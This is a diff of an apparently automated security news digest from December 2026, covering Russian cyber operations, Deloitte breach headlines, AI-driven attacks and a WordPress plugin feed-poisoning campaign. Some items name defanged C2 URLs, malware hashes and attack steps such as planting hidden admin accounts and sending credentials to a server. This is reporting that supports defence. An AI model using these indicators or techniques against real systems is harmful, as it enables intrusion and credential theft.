-Burnham said the same unit, which conducts cyber operations for the FSB, was likely behind a cyberattack in December 2025 on Poland’s energy system. In July the U.K. and EU said the FSB’s Center 16 was responsible for the failed attack, which could have cut off electricity to 500,000 people had it succeeded.
-
-Advertisement. Scroll to continue reading.
-
-Britain did not say why it waited six months to publicly blame Russia, but such attributions usually come after a formal assessment by U.K. intelligence agencies. Officials also want time to help British energy companies strengthen their cyberdefenses.
-
-Burnham spoke as he flew to Miami for a G20 summit that Russian President Vladimir Putin was invited to attend by the host, U.S. President Donald Trump. Trump says Putin will participate by video conference.
-
-The U.K. takes over the G20 presidency for a year at the end of this week’s summit. Burnham said Putin will not be welcome at next year’s leaders’ gathering in Manchester.
-
-He said that if he was in a meeting in Miami and Putin joined remotely, he would “stay in the room and unequivocally call out Russia’s illegal invasion of Ukraine, and … call for an immediate ceasefire.”
-
-The British leader said that “we do not seek escalation with Russia.”
-
-“We seek resolution in terms of the conflict between Russia and Ukraine. That is a really important point to make,” Burnham said. “But we will defend our interests robustly.”
-
-European officials have blamed a series of disruptions and acts of sabotage across the continent on Russia’s hybrid operations, which fall in a “gray zone” between peace and war.
-
-In a newly declassified assessment, Britain’s Joint Intelligence Committee said Russia doesn’t want war with the West but is likely to intensify hybrid attacks in Europe in 2027.
-
-Britain’s top military officer, Chief of the Defense Staff Richard Knighton, said Putin will probably undertake “increasingly assertive” activity against NATO states that falls just below the threshold of war, in an attempt to divide allies and weaken support for Ukraine.
 
 ### [Malware Found in Official Mailbird Email Client Installers and In-App Updates for Windows](https://thehackernews.com/2026/12/malware-found-in-official-mailbird.html)
 2026-12-14 · The Hacker News
@@ -4931,30 +6735,6 @@ What’s next
 
 In the next post, we’ll look in detail at crossing the next trust boundary and reaching the Overlay, specifically the part made up of provider components. As a reminder, this includes billing, backup, monitoring, and access control systems, as well as internal APIs.
 
-### [Trump Orders Federal Cybersecurity Review as AI-Fueled Attacks Hit States](https://www.securityweek.com/trump-orders-federal-cybersecurity-review-as-ai-fueled-attacks-hit-states/)
-2026-12-14 · SecurityWeek
-Evidence: press · single source · full text
-
-> Cyberattacks impacted government payroll and unemployment insurance benefit systems in more than a dozen states this week, possibly delaying some employee paychecks and changing...
-
-President Donald Trump directed his administration Friday to require states that receive some federal grants to follow basic security protocols, as part of a presidential memorandum ordering a cybersecurity review across the federal government’s civilian agencies.
-
-Trump’s memo outlined his administration’s response to the growing capabilities of artificial intelligence, which have supercharged cyberattacks and system outages that are exposing vulnerabilities inside critical infrastructure, banking systems and the digital tools that millions of people use daily around the world.
-
-Cyberattacks impacted government payroll and unemployment insurance benefit systems in more than a dozen states this week, possibly delaying some employee paychecks and changing the way unemployment claims must be filed. Maryland Gov. Wes Moore declared a state of emergency Friday in response to the outage.
-
-Trump’s memo also directs his administration to use advanced AI tools to shore up their own cybersecurity, upgrade older technology and consider whether some of their systems should be disconnected from the internet. The explosion of hacking capabilities is especially troublesome for government agencies with limited funds and outdated technology cobbled together over decades.
-
-He directed his administration to encourage companies to voluntarily share information. The administration wants to ensure AI companies don’t face antitrust scrutiny or other regulatory concerns for sharing safety information, according to a senior administration official, who spoke on condition of anonymity under ground rules set by the White House for a call with reporters.
-
-AI has made it easier than ever for hackers to find and exploit vulnerabilities across the internet, and the rush to patch software has sometimes created unintended consequences, breaking the systems while trying to secure them.
-
-Advertisement. Scroll to continue reading.
-
-Not even the U.S. intelligence community or the nation’s most sophisticated banks and tech companies have been immune. Apple, JPMorgan Chase, and Microsoft had systems go down last month.
-
-The National Security Agency temporarily lost access to an internal system for classified communications, and an unclassified CIA system that handles open-source intelligence was breached.
-
 ### [Why blaming AI as ‘rogue’ is the wrong fix for AI security failures](https://www.csoonline.com/article/4259891/why-blaming-ai-as-rogue-is-the-wrong-fix-for-ai-security-failures.html)
 2026-12-14 · CSO Online
 Evidence: press · single source · full text
@@ -5107,10 +6887,6 @@ Review the HTTP.sys error logs as well as the site logs. Requests rejected by pa
 
 Search logs for the request and file indicators listed in “Appendix A”
 
-### [AI-Powered Hackers Target 100 Companies in a Month as Cybercrime Industrializes](https://news.google.com/rss/articles/CBMiiAFBVV95cUxQVXVzMzVyOUtwY29qTGZ5aVh4WnRsZVpweldVZE51RC1wZFFoSXVMa24tMGJld3Y0U0g2MERWVzdEWWRURDcxa05sNFpObzZDczlsRUVtVjFKYnMyUVE3d2NHbmVFUzZKV1I1dmlGd0lzajk4T0JqUjVlOXZZUWJBcVNRcnFHeG5s?oc=5)
-2026-12-14 · Google News: Trellix · Trellix
-Evidence: aggregator · aggregator only · no text
-
 ### [A week in security (December 7 – December 13)](https://www.malwarebytes.com/blog/news/2026/12/a-week-in-security-december-7-december-13-2)
 2026-12-14 · Malwarebytes Labs
 Evidence: first-party · single source · full text
@@ -5215,9 +6991,17 @@ Xavier Mertens (@xme) Senior ISC Handler | SANS Principal Instructor | Freelance
 2026-12-14 · Google News: Deloitte · Deloitte
 Evidence: aggregator · single source · no text
 
+### [Deloitte payroll data breach exposes US employee information](https://news.google.com/rss/articles/CBMiugFBVV95cUxORUNPQjl3UzBDQTlQUDlxWWx6RlRfU0NOQjZMUzJvRlJXOGZEdUVkMDQ3bk03aWJjY1VhUFRWMzg4aXN5LTJobTFDRUNxSkR6aFkwVVZzOTdwRnlwWjBJeGQ2d05KOWtpWkdxeDJzMDdlVF9mRUdJS1E4TjNPTE1sb1FLZ2swZGQ2M0tUenZqa2FhRXZsdXF4Q2JwcEZWZHdjdlU5THVIVlItWTJlTnhvMEtOMEw1UWhCMnfSAb8BQVVfeXFMT1lDcDhaaERRa1h2VXFEM29nX25tajc3VV9jZnQtT0dpeEw2dFphcHRkLTNFSjcwZHBGVE9hWWV5UWpHOGl5TVdnNHVIdGdHZUstSTVwUFRZWmY3S1NGdWo2SllRNkw1N0oxM2FlZnkxdGtLcFVERlpSRWRrYWJLcDBSSW5xYUN4aUVFbnkwRGJCVVlBQVR5eUYzbG9vYXZPdEp6Z3oyRllCY0FyMWhUdzRzdndGSnBTaHBQM29DZVE?oc=5)
+2026-12-14 · Google News: Deloitte · Deloitte
+Evidence: aggregator · single source · no text
+
 ### [Deloitte reports cyberattack involving US employees' payroll data](https://news.google.com/rss/articles/CBMiwwFBVV95cUxNOTZCa3JVQ1ZWZmRvX2E1UllOa3h5eWNiSzRvOXNXTzNxNUxUQUE3SS1qZUJHTVFxbDRVVm40cGNsR1BueW5aOWtaUFEtdXVTNWtjbFY5S0pnZXVrbERpdnZiNHBJNFB5dHRUNFRYSXRNRVFFak5UZ1VKV1NFeEU5SndtZTl6Zk1YNnlsQVlDdkxrOE5XZS1xajduTXY3bV9LYzFaNmJQQ0hmOF91dVlLcGJvY1pUeXVlV3huMll2MTBVMFE?oc=5)
 2026-12-14 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
+
+### [Deloitte hit by cyberattack: What we know about the breach of employee payroll data](https://news.google.com/rss/articles/CBMi0gFBVV95cUxOWFJHek5mNkQ2LUhwaGJiTndXYWlHNkVDelg3MjhISDhOV2VGOGQ0Z0lZMHR4VGNLdFJjLUJBTUlIOF8tdmlyekw4MWROLWlSeFljQWpva0FDeENYUHJjQzBDZXRydGlKbVpTTXlwTVJNWTF5M3RUUE9fTWliVGtxcS1VSjZIRjF2cjJwZXp5LUdTa1RlVzVXYm4za05HcEZQSlBuR2dJcElRbWhaZzdRcktTVFU0WlVWTTktOGJQSHQ2Wk9hWVd4aXNiMEJodjdQX0E?oc=5)
+2026-12-14 · Google News: Deloitte · Deloitte
+Evidence: aggregator · single source · no text
 
 ### [What is ARTEX? A cybersecurity expert explains hackers’ new AI-powered tool](https://news.google.com/rss/articles/CBMirAFBVV95cUxOcXpTWFZYdV9WWC1uZWp0LWlaVkpYcUNDazZ5Z0E1cno5M1lOeS11MnJ1YU9INlJVdFZHVFZZbnZSdVJWOU5laFVkWkJWdHROY2Zua3RQaUhxaHppYXROYnhsLXZON3VrSG5tWHJXMmppQS1sNWZHQWpCczNCS0JDSHFzeVNpRUVyMjlNdHVteUo3SW4tRnItZEJWZ2htaEktOVRuNldpYzBJTDRF?oc=5)
 2026-12-14 · Google News: Trellix · Trellix
@@ -5282,22 +7066,6 @@ Okta’s response
 Our Security team has reviewed HashiCorp’s security bulletin (HCSEC-2026-64) and evaluated potential exposure across our infrastructure. We have confirmed that Okta and Auth0 platforms are not impacted.
 
 Okta and Auth0 production platforms and services do not rely on the affected HCP Terraform environment. HashiCorp has independently confirmed this assessment. We will continue to monitor HashiCorp’s ongoing investigation and provide updates if new material information is disclosed.
-
-### [SinCity Hosting LLC’s “Request for Official Company Documentation”](https://databreaches.net/2026/12/13/sincity-hosting-llcs-request-for-offical-company-documentation/)
-2026-12-13 · Databreaches.net
-Evidence: press · single source · excerpt only
-
-> This episode of “Chilling Effects” is brought to you by SinCity Hosting LLC’s “Executive Management,” Cornel-Ilarie Munteanu
-
-This episode of “Chilling Effects” is brought to you by SinCity Hosting LLC’s “Executive Management,” Cornel-Ilarie Munteanu. As background: DataBreaches reported on a data security incident the firm experienced, and we requested documentation to support some of its claims. They responded with a “Formal Legal Notice” email with demands and requests, some of which were...
-
-### [This autumn, AI agents began stealing money from lenders and banks — read Group-1B’s report](https://databreaches.net/2026/12/13/this-autumn-ai-agents-began-stealing-money-from-lenders-and-banks-read-group-1bs-report/)
-2026-12-13 · Databreaches.net
-Evidence: press · single source · excerpt only
-
-> Behind these attacks are free tools that carry out an intrusion on their own once the operator names a target
-
-On 19 October, a program drained a Hyderabad lender with 183 transfers in 87 minutes. One every 28 seconds. A year ago, analysts treated scenarios like this as predictions. This autumn, they made headlines. Behind these attacks are free tools that carry out an intrusion on their own once the operator names a target. They...
 
 ### [Booz Allen Cybersecurity Benchmark Highlights Defensive AI Limitations as Autonomous Attack Capabilities Expand](https://news.google.com/rss/articles/CBMimgFBVV95cUxPYUdDY0NxU200VkFpaHJvaTVtTUw2eUVEelFqbmg2WmttVjljRXM2Q25DYWtacU9tRGRkb2pnVW9Kbi1LWUNxUTVCMl9sLXlrcFJoelNuNGtTYmdobkJZM1dXeXRWTVZjYjlVRnpsWnp5ZW5aY3E0M0NGQnl5ckJsR3FWQmhXRDVqYU4yWnFCN1lST3V0UmM1Ui1n?oc=5)
 2026-12-13 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
@@ -5388,10 +7156,6 @@ WACRELAY, a passive/active Windows backdoor with network relay capabilities
 Volexity has assessed with medium confidence that StormBamboo is part of a larger organization that contains multiple, distinct working groups, resulting in consistent yet distinct tradecraft and intrusion sets.
 
 "StormBamboo aims to run a consistently high number of phishing campaigns at once while dedicating extra effort to specific, targeted operations against hardened targets," the company said. "The HEADACHE and Sliver activity discussed in this blog falls into the former category."
-
-### [Deloitte Data Breach Highlights Growing Cybersecurity Risks For South African Businesses](https://news.google.com/rss/articles/CBMitgFBVV95cUxQQTZXWk85c3JhYVNnYlJRTHJFSkRpc3FGWmdhQ2hvSWtmbDdTQ2V2OGRCbVlTdV80UW54Vkk4SW9BXzZUMkJQM3NfcTE0a1RFdmhyZnhndnJoeFlzZ2IzYVcyMjRRdEpTQ2xxZFUyN2xOZUpyN1Y4T0JXMzFJemhNRy1CMXY1ekdpaS1ZTXpKMWJ3c1JrM3pMZ1Z5bGZxamlwZ3NVRVFmVXg1a2Y1Qy1rSzV2aG9Rd9IBvgFBVV95cUxOUnRZZjllQ3RSYUxHTWJvX0M1MVBRVlFYak4tdDgzVld2d0VUZk5GMmM5bzNzQ2gyZDZkR0xxdFZaV043cE50TW5kQ3Rya0RsYmJoblVoT2tEMWJoTk40X3lJYnFOMzAxRlJ3VUg2bG02UWpwYmFEYUNILTJ4VlpZYThPbzV1Nk9McEJpX2lLenV1NmIwVWJ5UW80OGtseEI4X296OEkzajZ5RGtGeTAxWmtjY3hyaVNKQVRTQ3Z3?oc=5)
-2026-12-13 · Google News: Deloitte · Deloitte
-Evidence: aggregator · aggregator only · no text
 
 ### [NemesIIS leads to multiple strains of ransomware](https://www.sophos.com/en-us/blog/nemesiis-leads-to-multiple-strains-of-ransomware)
 2026-12-13 · Sophos Blogs · Sophos
@@ -6246,10 +8010,6 @@ MyApp spawning shell/curl probes. A later curl-to-osascript chain would mean the
 ### [Deloitte says US employee payroll data affected by cybersecurity incident](https://news.google.com/rss/articles/CBMivAFBVV95cUxQSE82YlFQcXliNVZXMHZlSTZDZG4zdERfcWtjZ2JSbnE5WU9wU2taaENYTjdlVG9ES2tTdV95QnJxbGhnVnhXVHAtNjRBcmRvdVNFLWE0UFJpeVUxcElhQmhfT0JOUnAwTFRCZFFxLUw1eGhwZDJ6emQzVnlJOUFzSkNzb0xBLXRKNXRTTFB4UmNqMWtxaFFCcHoyMTBBbDBPY1VMWVB0RUtHVHhBRXo2UGRMZ0NDdGY2NnRaMw?oc=5)
 2026-12-11 · Google News: Deloitte · Deloitte
 Evidence: aggregator · single source · no text
-
-### [Was Deloitte hacked? Yes: US employees' payroll data was exposed; clients not affected, firm says](https://news.google.com/rss/articles/CBMiuwFBVV95cUxPVU9janJaRG00QUU1UFVCVWJSNWMtNktqMnRjb2t6NHNqSXphQkgyME1VMXJiTW1GRXhuZlY2cHFVeFdlZmVLTWlPZHFTSXN1Um5LdlU4cmFlQ0RXUUR5dGhJY09rS3RMaEg4UURRN3JCcDh6X1BoUmF5MUpxOHU2YkdfV2xXSkNaLTFSQzB4OTVZQkR2czVDbWoxRU5hUHg5UVJxTG12ZTllcEE0dU9yY092Qk9xaS1Fc3FN?oc=5)
-2026-12-11 · Google News: Deloitte · Deloitte
-Evidence: aggregator · aggregator only · no text
 
 ### [Deloitte says US employee payroll data affected by cybersecurity incident](https://news.google.com/rss/articles/CBMiygFBVV95cUxQY1djajJmMmg3bG41NkUzUVd6bDdaT0tNOXQzbnpxeFRWYjFvYUZkZ0pZQWRjMENod3l6X01aQ1VIbzZWNDdkRXktLUd0bV9OM0FzYV9FYjhCTmgxWUhxOXZFaEJPZFY2ME1ITm5PZ096RnJSNGgyYVk1TXQwVTZkQzdqN3U2d3pwOG1XUDdqYXFlQVhaN2dhd1JiZkJKZ2w5elVqVjUtU0hhbFU2NmZDak1OSGwxRDdYektzdnBBamcyeUtRbHYyUzF30gHPAUFVX3lxTE1MWDU4Zl80OEYxdkc5d2FRbno5aTdlUklVcXptaEhDQklTQmEzNUoyTmIwTXoxaFZUanQ0bmQ2VXpHejc1T3JJaTRWTlFaMFcwcml0YjRHRVltckJjck1GY3NDUW8yaDRaZVUxV09vbEk5RW90RDZidXdqbXBYeXprbVlIbmg1VDBkWFZNTHpwcW1jV0Vla3Z2TVlzOFZhTDhZdHRtY2FZbGQ2ZzQ5SmdwbGwxaEp6TEhPWmpoeE1WZ3VHTjlXcEpyaUx6dFYwTQ?oc=5)
 2026-12-11 · Google News: Deloitte · Deloitte
@@ -7675,10 +9435,6 @@ Existing LLM-based higher-order detection rules offer another way to correlate a
 
 The detection rule is available in the Elastic detection rules repository, Multiple Elastic Defend Alerts from an Agentic Attack and the response workflow Isolate Host on Agentic Attack Alerts is in the Elastic workflows repository.
 
-### [AI hacked my toaster! How to protect yourself against the latest wave of security breaches](https://news.google.com/rss/articles/CBMib0FVX3lxTE5WYURnTEtoTVBfNURPM2czdlRNRGlnWUdjVkZua2IxWUNJQnZ3aUxIRTRaY0U1TTRuNlhLWGI2RGtBbGhFbHlLM0dpYTJVOVl6cUdZcmdEa2lBaEtIdWluLVpXdERkWUI5UWYyVzZ6aw?oc=5)
-2026-12-11 · Google News: Optiv · Optiv
-Evidence: aggregator · aggregator only · no text
-
 ### [UK Launches National Cyber Action Plan With World-First Ransomware Payment Ban](https://cyble.com/blog/uk-national-cyber-action-plan/)
 2026-12-11 · Cyble
 Evidence: first-party · single source · full text
@@ -8987,6 +10743,50 @@ ae69dab74fa773597a49fa1258add8d2: Lattice Node.js wrapper
 
 According to CNET. Read their review →
 
+### [Malwarebytes earns PCMag Editors’ Choice, five Readers’ Choice wins, and a perfect AV-TEST score](https://www.malwarebytes.com/blog/product/2026/12/malwarebytes-earns-pcmag-editors-choice-five-readers-choice-wins-and-a-perfect-av-test-score)
+2026-12-10 · Malwarebytes Labs
+Evidence: first-party · single source · full text
+
+> PCMag Readers’ Choice 2026 For the second year running, PCMag readers ranked Malwarebytes first for both PC security suites and Android antivirus
+
+The year is coming to a close, and we’re celebrating some big wins for Malwarebytes.
+
+PCMag named Malwarebytes Premium Security an Editors’ Choice, giving it 4.5 out of 5 stars after testing how well it protected against malware and phishing.
+
+We also picked up five PCMag Readers’ Choice awards, including best PC security suite, and earned a perfect 18 out of 18 in AV-TEST’s latest Windows 11 security test, nabbing another Top Product award.
+
+Here’s a closer look at the results.
+
+PCMag Editors’ Choice
+
+PCMag lead security analyst Neil J. Rubenking gave Malwarebytes Premium Security 4.5 stars and an Editors’ Choice award. In his hands-on malware protection test, Malwarebytes detected 99% of samples and scored 9.8 out of 10, ahead of fellow Editors’ Choice products Bitdefender Antivirus Plus and Norton AntiVirus Plus.
+
+Browser Guard, our browser extension, detected 100% of the phishing sites in PCMag’s test. Rubenking also looked at independent lab results, where Malwarebytes received top scores from four of the five labs he follows.
+
+PCMag Readers’ Choice 2026
+
+For the second year running, PCMag readers ranked Malwarebytes first for both PC security suites and Android antivirus. Our security suite scored 9.5 out of 10 for overall satisfaction and 9.6 for trustworthiness, earning a separate award for Most Trustworthy Security Suite. On Android, performance was our highest score at 9.4.
+
+Malwarebytes also reclaimed the top spot for PC antivirus. We held the title from 2020 through 2023, and Bitdefender won the next two years. This time, Malwarebytes led in overall satisfaction, ease of use, and tech support. It was also readers’ top pick for free PC antivirus.
+
+One reader told PCMag:
+
+“Malwarebytes is my first choice for malware removal. It has saved the day many times for me.”
+
+PCMag readers also rated our virtual private network (VPN), giving it a 9.4 out of 10 for setup, tying for first place, and an 8.6 for trustworthiness, placing us second.
+
+AV-TEST Windows Consumer Security Product Test
+
+In September and October, independent testing lab AV-TEST challenged 16 home security products with real-world threats on Windows 11. The lab tested the latest publicly available version of each product with its default settings.
+
+AV-TEST measured each product’s ability to block malware, its impact on PC performance, and how often it flagged safe files or websites as threats. Malwarebytes Premium scored six out of six in all three categories, earning us another Top Product award. We’ve received that endorsement more than a dozen times since we first started participating in 2018.
+
+Thanks to everyone who put Malwarebytes to the test, and to the readers who took the time to tell PCMag how it’s worked for them. We’re proud to build the protection you count on every day.
+
+“One of the best cybersecurity suites on the planet.”
+
+According to CNET. Read their review →
+
 ### [Malicious Customer Complaints Deliver a New RMM Tool and PureHVNC RAT](https://feeds.fortinet.com/~/976502435/0/fortinet/blogs~Malicious-Customer-Complaints-Deliver-a-New-RMM-Tool-and-PureHVNC-RAT)
 2026-12-10 · Fortinet Blog · Fortinet
 Evidence: first-party · 3 sources · full text
@@ -9102,50 +10902,6 @@ EXE
 DLL
 
 e4840cb02b11002f67bf6bc72b731916d57376ec435c4c62f4ac5bf7ce3078f7 c592c49c046d89dcbe40d33bea666c6ea2aeba47787be6604f704c1f27b2b86b
-
-### [Malwarebytes earns PCMag Editors’ Choice, five Readers’ Choice wins, and a perfect AV-TEST score](https://www.malwarebytes.com/blog/product/2026/12/malwarebytes-earns-pcmag-editors-choice-five-readers-choice-wins-and-a-perfect-av-test-score)
-2026-12-10 · Malwarebytes Labs
-Evidence: first-party · single source · full text
-
-> PCMag Readers’ Choice 2026 For the second year running, PCMag readers ranked Malwarebytes first for both PC security suites and Android antivirus
-
-The year is coming to a close, and we’re celebrating some big wins for Malwarebytes.
-
-PCMag named Malwarebytes Premium Security an Editors’ Choice, giving it 4.5 out of 5 stars after testing how well it protected against malware and phishing.
-
-We also picked up five PCMag Readers’ Choice awards, including best PC security suite, and earned a perfect 18 out of 18 in AV-TEST’s latest Windows 11 security test, nabbing another Top Product award.
-
-Here’s a closer look at the results.
-
-PCMag Editors’ Choice
-
-PCMag lead security analyst Neil J. Rubenking gave Malwarebytes Premium Security 4.5 stars and an Editors’ Choice award. In his hands-on malware protection test, Malwarebytes detected 99% of samples and scored 9.8 out of 10, ahead of fellow Editors’ Choice products Bitdefender Antivirus Plus and Norton AntiVirus Plus.
-
-Browser Guard, our browser extension, detected 100% of the phishing sites in PCMag’s test. Rubenking also looked at independent lab results, where Malwarebytes received top scores from four of the five labs he follows.
-
-PCMag Readers’ Choice 2026
-
-For the second year running, PCMag readers ranked Malwarebytes first for both PC security suites and Android antivirus. Our security suite scored 9.5 out of 10 for overall satisfaction and 9.6 for trustworthiness, earning a separate award for Most Trustworthy Security Suite. On Android, performance was our highest score at 9.4.
-
-Malwarebytes also reclaimed the top spot for PC antivirus. We held the title from 2020 through 2023, and Bitdefender won the next two years. This time, Malwarebytes led in overall satisfaction, ease of use, and tech support. It was also readers’ top pick for free PC antivirus.
-
-One reader told PCMag:
-
-“Malwarebytes is my first choice for malware removal. It has saved the day many times for me.”
-
-PCMag readers also rated our virtual private network (VPN), giving it a 9.4 out of 10 for setup, tying for first place, and an 8.6 for trustworthiness, placing us second.
-
-AV-TEST Windows Consumer Security Product Test
-
-In September and October, independent testing lab AV-TEST challenged 16 home security products with real-world threats on Windows 11. The lab tested the latest publicly available version of each product with its default settings.
-
-AV-TEST measured each product’s ability to block malware, its impact on PC performance, and how often it flagged safe files or websites as threats. Malwarebytes Premium scored six out of six in all three categories, earning us another Top Product award. We’ve received that endorsement more than a dozen times since we first started participating in 2018.
-
-Thanks to everyone who put Malwarebytes to the test, and to the readers who took the time to tell PCMag how it’s worked for them. We’re proud to build the protection you count on every day.
-
-“One of the best cybersecurity suites on the planet.”
-
-According to CNET. Read their review →
 
 ### [Deepfake Awareness Training | Managed SAT Episode Generator for Employees](https://www.huntress.com/blog/deepfake-awareness-training-episode-generator)
 2026-12-10 · Huntress Blog · Huntress
@@ -10953,24 +12709,6 @@ Elastic Security Labs is the threat intelligence branch of Elastic Security dedi
 
 Follow Elastic Security Labs on Twitter @elasticseclabs, and check out our research.
 
-### [Report: Ransomware Attacks Rose by Nearly 40% in Q3 2026](https://blog.knowbe4.com/report-ransomware-attacks-rose-by-nearly-40-in-q3-2026)
-2026-12-09 · KnowBe4 Blog
-Evidence: first-party · single source · full text
-
-> Exploitation and ClickFix-style attacks together now account for nearly half (47%) of the ransomware initial access in the cases we investigated
-
-Reported ransomware attacks rose by 38% in Q3 2026 compared to the previous quarter, according to a new report from Beazley Security. Social engineering remains a leading initial access vector for ransomware, with many of these attacks involving ClickFix-style deception.
-
-“[R]ansomware deployment and extortion activity generally followed a ClickFix foothold by two to three weeks,” the researchers write. “These lures are cheap to deliver at scale, and such a gap in the timeline before impact is consistent with access brokers selling access to ransomware affiliates. Once hands-on activity began, operators set up persistent remote access, exfiltrated data, and prepared for ransomware deployment. Exploitation and ClickFix-style attacks together now account for nearly half (47%) of the ransomware initial access in the cases we investigated. In other words, an organization that has addressed credential and MFA controls has covered only about half of how ransomware got in this quarter. Consistent, timely patching of internet-facing applications and hardened controls on user workstations are essential parts of a resilient security program.”
-
-Notably, Beazley also investigated an attack run almost entirely by AI agents in Q3. These types of attacks are still rare, but will grow more common as AI becomes more advanced and accessible.
-
-“The operation consisted of a central operator agent and server, plus two attack servers that could each carry on if another was blocked or went offline,” the researchers explain. “The agents organized their work around four goals (code execution, financial access, data theft, internal access) and leveraged about 270 attack scripts on the fly, specifically to target this organization. The agents launched about a dozen known exploits against VPN, file transfer, and backup products, targeting vulnerabilities disclosed from 2019 to 2026, but the systems were patched. The agents also autonomously attempted to abuse credentials but were stopped by MFA. Eventually, the agents discovered and exploited a .NET ViewState vulnerability in a custom-built application and used it to uncover a service account credential. From there, the autonomous attackers established persistence, moved laterally, and exfiltrated sensitive data.”
-
-KnowBe4 empowers your workforce to make smarter security decisions every day. Over 70,000 organizations worldwide trust the KnowBe4 Platform to strengthen their security culture and reduce workforce risk.
-
-Beazley Security has the story: https://www.prnewswire.com/news-releases/ransomware-incidents-surged-38-in-q3-302944597.html
-
 ### [China-Nexus Threat Actor Weaponizes Cairn In Large-Scale AI-Assisted Attack](https://www.zscaler.com/blogs/security-research/china-nexus-threat-actor-weaponizes-cairn-large-scale-ai-assisted-attack)
 2026-12-09 · Zscaler ThreatLabz · Zscaler
 Evidence: first-party · single source · full text
@@ -12161,10 +13899,6 @@ Input Capture: Web Portal Capture (T1056.003)
 
 Kit logs sign-in request bodies, cookies, and token-call replies to .d/ev.jsonl
 
-### [Booz Allen report finds AI defense lags behind AI attack tools By Investing.com](https://news.google.com/rss/articles/CBMiwAFBVV95cUxPeTVmN0lwcFdRc1RXSFltZ09DSFduelllbVd2eGVaZmh5OFI0YlJBa2dORk5wSTR5ako4eC1mUUVnOHgtVzB0MEJIaFRFWXM3LTZOMFlZTHZSU2cxQ2FjTGJqUThyOXlvZTVsVUpWR180dXFEVXAyVUdwanQ4ajV4MGRFVGNlTkdNNGNQS0Fwcy1FZDlDTW4tWEpTM1VJREVKSVppNVBEYkhZT2Nra3ZYRk5raGZFaFFkemhaaklpS00?oc=5)
-2026-12-09 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
-Evidence: aggregator · aggregator only · no text
-
 ### [Booz Allen Research Reveals AI-Enabled Attacks Outpace Defensive Capabilities](https://news.google.com/rss/articles/CBMijAJBVV95cUxNRlNXMkxxOWh0ekF6Rk5YSWxON05QNlppMzdzZWFXMFVhOFl3bXFWMGVpenBZblZPZkF0MEc3WDVZTF9uMERXanVMSTkxWXNPSFhWUGVSQ3hYN05jOTFnQnlhQlpOX0p2cXR2aUpkUEFTcUZjcFl0c1J0eEozWmYweHE4X2RmWTQ3bTZBSENmSHFRN2hWa2tEMU01ZmFRQmRPTm1BOXBrQXMyRTVDZjdzV1ZIeFNuaUEzR1FWalBIbWxwZHZBa0NDckRaRDVRN3BWbTRRX0ktQjBPNkVXOWhmYjg3MGdaYTVjTXBSWkNnQTdIdjAxc2hiUFRXT1lNTlhSYmRreWd4bzJUTTFp?oc=5)
 2026-12-09 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 Evidence: aggregator · aggregator only · no text
@@ -12470,72 +14204,6 @@ Muzahir hopes nonetheless that his work can inspire more victims—on both sides
 Blueprint's Dreyfus says she has no doubt that Muzahir, like other whistleblowers whose work her organization has recognized, has already given hope to others like him.
 
 “It offers a really important role model for other whistleblowers and shows that there's this path,” she says. “That sort of genuine openness can actually be completely inspirational to dozens of other people who are in a position to reveal serious wrongdoing.”
-
-### [Hackers Poison WordPress Plugin Notification Feeds to Plant Hidden Admin Accounts](https://thehackernews.com/2026/12/hackers-poison-wordpress-plugin.html)
-2026-12-09 · The Hacker News
-Evidence: press · single source · full text
-
-> Attacker-controlled notifications have been found on two vendor-operated feeds, with the malicious notice executing only on Kubio so far - Kubio, SiteLeads, iConvert Email...
-
-Cybersecurity researchers have disclosed details of a software supply chain attack targeting the ExtendThemes ecosystem by poisoning the notification feeds associated with eight WordPress plugins to run malicious JavaScript and create rogue administrator accounts.
-
-"The attackers did not modify plugin source code on WordPress.org. Instead, the threat actors poisoned the remote notification feeds that ExtendThemes plugins use to display promotional notices in the WordPress dashboard," Wordfence security researcher Alex Thomas said.
-
-When the malicious notice is displayed, it can be used to run arbitrary JavaScript code in the browser of any logged-in user who opens wp-admin, and then abuse the administrator access to create additional administrator accounts, install a fake plugin, and create a second, hidden administrator account, and then send the new credentials to a command-and-control (C2) server.
-
-The following WordPress plugins are affected -
-
-Kubio AI Page Builder [kubio] <= 2.9.5
-
-Colibri Page Builder [colibri-page-builder] <= 1.0.392
-
-Mesmerize Companion [mesmerize-companion] <= 1.6.179
-
-One Page Express Companion [one-page-express-companion] <= 1.6.55
-
-Materialis Companion [materialis-companion] <= 1.3.61
-
-SiteLeads [siteleads] <= 1.3.0
-
-iConvert Email Marketer [iconvert-email-marketer] <= 1.2.1
-
-iConvert Promoter [iconvert-promoter] <= 1.3.0
-
-The WordPress Plugins Team has taken the step of temporarily disabling downloads for six of them, pending a full review. The first confirmed compromise was reported on December 6, 2026. A fix for remote notification messages has been committed in Kubioversion 2.9.5.1. As of writing, the latest version of the plugin is 2.9.6.
-
-The attack, at its core, takes advantage of the notification component built into the plugins to serve promotional notices from a vendor-controlled WordPress REST API endpoint in the form of admin notices in the WordPress dashboard. Attacker-controlled notifications have been found on two vendor-operated feeds, with the malicious notice executing only on Kubio so far -
-
-Kubio, SiteLeads, iConvert Email Marketer, and iConvert Promoter: https://kubiobuilder[.]com/wp-json/wp/v2/notification
-
-Colibri Page Builder, Mesmerize Companion, Materialis Companion and One Page Express Companion: https://extendthemes[.]com/wp-json/extendthemes/v1/notifications
-
-All plugins are vulnerable to a cross-site scripting (XSS) flaw via the "message" field of the vendor's remote notification API, which stems from missing output escaping.
-
-"An attacker who can alter a vendor notification feed can inject arbitrary web scripts into wp-admin pages," Thomas said. "The four legacy plugins fetch their feed over HTTP, so an attacker able to tamper with that network traffic could also deliver a malicious notice. If a malicious notice passes a plugin's display checks, its script runs when a logged-in user opens one of those pages."
-
-The poisoned Kubio feed is designed to serve a notification that executes JavaScript hosted on the C2 server ("kiingxross[.]com/c-assets/loader.js") in an administrator's session. It performs the following steps -
-
-Checks if the site is already infected by sending a request to the C2 server.
-
-If not, it initiates two independent attack chains in parallel -
-
-Chain 1:
-
-Create a visible rogue administrator account with a 16-character password and send the account details back to the C2 server.
-
-Chain 2:
-
-Install a fake plugin named "WP Object Cache Extension" that's neither activated nor does anything when loaded by WordPress.
-
-Create a second administrator account with a username that masquerades as support or backup, and send the account details back to the C2 server.
-
